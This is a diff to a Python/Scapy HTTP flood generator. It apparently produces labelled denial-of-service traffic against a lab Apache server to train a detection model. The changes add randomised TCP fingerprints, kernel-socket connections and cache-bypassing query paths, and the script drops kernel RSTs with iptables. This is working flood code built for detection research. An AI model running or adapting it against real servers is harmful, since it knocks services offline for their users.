@@ -1,11 +1,14 @@
 """
 HTTP Flood generator (application layer) — Scapy.
 
-Each worker repeatedly:
-  1. completes a real TCP handshake with Scapy (SYN -> SYN-ACK -> ACK)
-  2. sends one or more HTTP GET requests on that connection
-  3. closes it with RST+ACK and starts again
-The victim's Apache answers every request, so its resources are exhausted.
+Each worker repeatedly opens a connection, sends one or more HTTP GET requests
+and starts again; the victim's Apache answers every request, so its resources
+are exhausted. Two kinds of connections are mixed (see --socket-share):
+  - Scapy  : handshake built packet by packet (SYN -> SYN-ACK -> ACK), GETs,
+             then RST+ACK
+  - socket : the Kali kernel's real TCP stack (like LOIC / HULK), the responses
+             are read and the connection is closed normally with FIN
+so the model learns the flood behaviour, not one way of closing connections.
 
 Because Scapy (not the Kali kernel) owns these connections, the kernel's own
 RSTs are dropped with iptables during the attack (removed automatically).
@@ -15,11 +18,13 @@ Examples (on Kali, from the repo root):
   sudo python3 traffic_gen/httpflood.py --session httpflood_02 --rate 300 --workers 16 --requests 5
   sudo python3 traffic_gen/httpflood.py --session httpflood_03 --rate 30 --random-paths   # low and slow
 """
+import http.client
 import random
 import threading
 import time
 
-from common import RateLimiter, base_parser, check_environment, drop_kernel_rst, write_label
+from common import (RateLimiter, base_parser, check_environment, drop_kernel_rst,
+                    random_profile, write_label)
 
 USER_AGENTS = [
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36",
@@ -29,6 +34,12 @@ USER_AGENTS = [
     "python-requests/2.32.3",
 ]
 PATHS = ["/", "/index.html", "/icons/ubuntu-logo.png"]
+
+
+def pick_path(args):
+    if args.random_paths:
+        return f"/?id={random.getrandbits(32)}"          # bypasses caches
+    return random.choice(PATHS)
 
 
 def http_request(host, path):
@@ -43,18 +54,16 @@ def one_connection(sock, IP, TCP, args):
     """One Scapy TCP connection with N HTTP requests. Returns the number of requests sent."""
     sport = random.randint(1024, 65535)
     isn = random.getrandbits(32)
-    syn = IP(dst=args.target) / TCP(sport=sport, dport=args.dport, flags="S", seq=isn,
-                                    window=64240, options=[("MSS", 1460)])
+    ttl, window, options = random_profile()
+    syn = IP(dst=args.target, ttl=ttl) / TCP(sport=sport, dport=args.dport, flags="S", seq=isn,
+                                             window=window, options=options)
     synack = sock.sr1(syn, timeout=1, verbose=0)
     if synack is None or TCP not in synack or (int(synack[TCP].flags) & 0x12) != 0x12:
         return 0
     seq, ack = isn + 1, synack[TCP].seq + 1
     sock.send(IP(dst=args.target) / TCP(sport=sport, dport=args.dport, flags="A", seq=seq, ack=ack))
     for _ in range(args.requests):
-        path = random.choice(PATHS)
-        if args.random_paths:
-            path = f"/?id={random.getrandbits(32)}"      # bypasses caches
-        data = http_request(args.target, path)
+        data = http_request(args.target, pick_path(args))
         sock.send(IP(dst=args.target) / TCP(sport=sport, dport=args.dport, flags="PA",
                                             seq=seq, ack=ack) / data)
         seq += len(data)
@@ -63,13 +72,30 @@ def one_connection(sock, IP, TCP, args):
     return args.requests
 
 
+def socket_connection(args):
+    """One kernel TCP connection with N keep-alive requests, closed with FIN."""
+    conn = http.client.HTTPConnection(args.target, args.dport, timeout=3)
+    try:
+        for _ in range(args.requests):
+            conn.request("GET", pick_path(args), headers={"User-Agent": random.choice(USER_AGENTS)})
+            conn.getresponse().read()
+        return args.requests
+    except OSError:
+        return 0
+    finally:
+        conn.close()
+
+
 def worker(args, stop_at, counters, lock):
     from scapy.all import IP, TCP, conf
     sock = conf.L3socket(iface=args.iface)
     limiter = RateLimiter(args.rate / args.workers)
     try:
         while time.time() < stop_at and not counters["stop"]:
-            sent = one_connection(sock, IP, TCP, args)
+            if random.random() < args.socket_share:
+                sent = socket_connection(args)
+            else:
+                sent = one_connection(sock, IP, TCP, args)
             with lock:
                 counters["connections"] += 1
                 counters["requests"] += sent
@@ -86,6 +112,8 @@ def main():
     p.add_argument("--workers", type=int, default=8, help="parallel threads")
     p.add_argument("--requests", type=int, default=1, help="HTTP requests per connection")
     p.add_argument("--random-paths", action="store_true", help="random query string on every request")
+    p.add_argument("--socket-share", type=float, default=0.3,
+                   help="fraction of connections made with the kernel's TCP stack (0-1)")
     args = p.parse_args()
     src = check_environment(args)
 
@@ -113,7 +141,7 @@ def main():
               f"{counters['failed']} failed handshakes in {stop - start:.1f}s")
         write_label(args, "HTTP_Flood", src, start, stop, "httpflood",
                     f"rate={args.rate} workers={args.workers} requests={args.requests} "
-                    f"random_paths={args.random_paths}")
+                    f"random_paths={args.random_paths} socket_share={args.socket_share}")
 
 
 if __name__ == "__main__":
